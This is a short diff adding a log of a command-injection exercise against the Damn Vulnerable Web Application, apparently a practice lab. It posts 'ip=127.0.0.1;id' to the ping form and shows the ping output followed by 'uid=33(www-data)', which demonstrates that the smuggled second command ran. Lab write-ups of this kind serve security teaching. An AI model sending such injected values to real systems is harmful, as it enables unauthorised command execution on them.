@@ -1,0 +1,16 @@
+# Command injection: append ;id to the ping input
+# level=low  2026-12-20 03:54:25 +0500
+$ POST /vulnerabilities/exec/  ip=127.0.0.1;id
+
+Command Injection :: Damn Vulnerable Web Application (DVWA)
+Command Injection
+Command Injection
+Ping a device
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.022 ms
+bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.044 ms
+bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.025 ms
+bytes from 127.0.0.1: icmp_seq=4 ttl=64 time=0.071 ms
+ping statistics ---
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+Command_Injection" target="_blank">https://owasp.org/www-community/
